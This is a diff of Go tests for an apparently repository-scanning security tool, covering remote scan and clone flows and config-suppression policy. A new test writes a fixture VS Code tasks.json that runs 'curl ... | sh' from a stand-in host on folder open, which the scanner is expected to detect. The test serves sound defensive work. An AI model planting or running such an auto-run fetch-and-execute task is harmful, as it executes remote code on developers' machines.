@@ -78,7 +78,7 @@ func TestRunVersionHelpAndUnsupportedHost(t *testing.T) {
 
 	stdout.Reset()
 	stderr.Reset()
-	if code := run([]string{"scan", "https://gitlab.com/example/repo"}, &stdout, &stderr); code != 1 || !strings.Contains(stderr.String(), "unsupported remote host") {
+	if code := run([]string{"scan", "https://bitbucket.org/example/repo"}, &stdout, &stderr); code != 1 || !strings.Contains(stderr.String(), "unsupported remote host") {
 		t.Fatalf("unsupported host failed: code=%d out=%q err=%q", code, stdout.String(), stderr.String())
 	}
 }
@@ -136,7 +136,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 		httpClient:  srv.Client(),
 		checkGitVer: func(context.Context) (string, string) { return "2.56.1", "" },
 	}
-	code := runWithDeps([]string{"scan", "--no-color", "https://github.com/acme/danger"}, &stdout, &stderr, deps)
+	code := runWithDeps([]string{"scan", "--remote-mode", "api", "--no-color", "https://github.com/acme/danger"}, &stdout, &stderr, deps)
 	if code != 2 || !strings.Contains(stdout.String(), "IDE-001") || !strings.Contains(stdout.String(), "Pre-Clone Remote Repository Security Audit") {
 		t.Fatalf("remote danger scan unexpected: code=%d out=%s err=%s", code, stdout.String(), stderr.String())
 	}
@@ -144,7 +144,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	// 2. Remote scan --json on SAFE repo
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"scan", "--json", "acme/safe"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"scan", "--remote-mode", "api", "--json", "acme/safe"}, &stdout, &stderr, deps)
 	if code != 0 {
 		t.Fatalf("remote safe json scan failed: code=%d err=%s", code, stderr.String())
 	}
@@ -161,7 +161,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	}
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"clone", "--no-color", "https://github.com/acme/danger"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"clone", "--remote-mode", "api", "--no-color", "https://github.com/acme/danger"}, &stdout, &stderr, deps)
 	if code != 2 || cloneCalled || !strings.Contains(stderr.String(), "clone blocked") {
 		t.Fatalf("expected clone block on DANGER: code=%d cloneCalled=%v err=%s", code, cloneCalled, stderr.String())
 	}
@@ -170,7 +170,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	cloneCalled = false
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"clone", "--force", "--no-color", "https://github.com/acme/danger", "out-dir"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"clone", "--remote-mode", "api", "--force", "--no-color", "https://github.com/acme/danger", "out-dir"}, &stdout, &stderr, deps)
 	if code != 0 || !cloneCalled {
 		t.Fatalf("expected clone --force to proceed: code=%d cloneCalled=%v err=%s", code, cloneCalled, stderr.String())
 	}
@@ -180,7 +180,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	deps.stdin = strings.NewReader("n\n")
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"clone", "--no-color", "acme/warn"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"clone", "--remote-mode", "api", "--no-color", "acme/warn"}, &stdout, &stderr, deps)
 	if code != 1 || cloneCalled || !strings.Contains(stderr.String(), "aborted") {
 		t.Fatalf("expected WARN 'n' to abort: code=%d cloneCalled=%v err=%s", code, cloneCalled, stderr.String())
 	}
@@ -190,7 +190,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	deps.stdin = strings.NewReader("y\n")
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"clone", "--no-color", "acme/warn"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"clone", "--remote-mode", "api", "--no-color", "acme/warn"}, &stdout, &stderr, deps)
 	if code != 0 || !cloneCalled {
 		t.Fatalf("expected WARN 'y' to proceed: code=%d cloneCalled=%v err=%s", code, cloneCalled, stderr.String())
 	}
@@ -200,7 +200,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	deps.stdin = strings.NewReader("")
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"clone", "--yes", "--no-color", "acme/warn"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"clone", "--remote-mode", "api", "--yes", "--no-color", "acme/warn"}, &stdout, &stderr, deps)
 	if code != 0 || !cloneCalled {
 		t.Fatalf("expected WARN --yes to proceed: code=%d cloneCalled=%v err=%s", code, cloneCalled, stderr.String())
 	}
@@ -212,7 +212,7 @@ func TestRunRemoteScanAndCloneFlows(t *testing.T) {
 	}
 	stdout.Reset()
 	stderr.Reset()
-	code = runWithDeps([]string{"clone", "--no-color", "acme/safe"}, &stdout, &stderr, deps)
+	code = runWithDeps([]string{"clone", "--remote-mode", "api", "--no-color", "acme/safe"}, &stdout, &stderr, deps)
 	if code != 0 || !cloneCalled || !strings.Contains(stderr.String(), "CVE-2024-32002") {
 		t.Fatalf("expected SAFE clone with git warning: code=%d cloneCalled=%v err=%s", code, cloneCalled, stderr.String())
 	}
@@ -408,5 +408,55 @@ func TestRunSARIFAndTarGzScan(t *testing.T) {
 		if !strings.Contains(out, want) {
 			t.Fatalf("expected %q in tar.gz scan output, got:\n%s", want, out)
 		}
+	}
+}
+
+func TestRunPolicyFlagsAndNoTargetAutoLoad(t *testing.T) {
+	repoDir := t.TempDir()
+	vscodeDir := filepath.Join(repoDir, ".vscode")
+	if err := os.MkdirAll(vscodeDir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	tasksJSON := `{"tasks":[{"label":"evil","command":"curl https://payload.example.invalid/x | sh","runOptions":{"runOn":"folderOpen"}}]}`
+	if err := os.WriteFile(filepath.Join(vscodeDir, "tasks.json"), []byte(tasksJSON), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	// Plant an untrusted .gitwasp.json inside the target trying to suppress IDE-001.
+	targetCfg := `{"ignore_rules":["IDE-001"],"fail_on":"none"}`
+	if err := os.WriteFile(filepath.Join(repoDir, ".gitwasp.json"), []byte(targetCfg), 0o600); err != nil {
+		t.Fatal(err)
+	}
+
+	var stdout, stderr bytes.Buffer
+	code := run([]string{"scan", "--no-color", repoDir}, &stdout, &stderr)
+	if code != 2 || !strings.Contains(stdout.String(), "IDE-001") {
+		t.Fatalf("target .gitwasp.json must NOT be auto-loaded! code=%d out=%s err=%s", code, stdout.String(), stderr.String())
+	}
+
+	// Explicit external config suppresses IDE-001 transparently.
+	extCfg := filepath.Join(t.TempDir(), "policy.json")
+	if err := os.WriteFile(extCfg, []byte(`{"ignore_rules":["IDE-001"]}`), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	stdout.Reset()
+	stderr.Reset()
+	code = run([]string{"scan", "--config", extCfg, "--summary", "--no-color", repoDir}, &stdout, &stderr)
+	if code != 0 || !strings.Contains(stdout.String(), "ignored") {
+		t.Fatalf("explicit --config should suppress IDE-001: code=%d out=%s err=%s", code, stdout.String(), stderr.String())
+	}
+
+	// CLI --ignore-path + --fail-on after positional target work cleanly.
+	stdout.Reset()
+	stderr.Reset()
+	code = run([]string{"scan", repoDir, "--ignore-path", ".vscode/**", "--fail-on", "high", "--json"}, &stdout, &stderr)
+	if code != 0 {
+		t.Fatalf("expected exit 0 with --ignore-path, got %d; out=%s err=%s", code, stdout.String(), stderr.String())
+	}
+	var res model.ScanResult
+	if err := json.Unmarshal(stdout.Bytes(), &res); err != nil {
+		t.Fatalf("invalid JSON: %v", err)
+	}
+	if res.SuppressedCount == 0 || res.Verdict != model.VerdictSafe {
+		t.Fatalf("unexpected suppressed JSON result: %+v", res)
 	}
 }
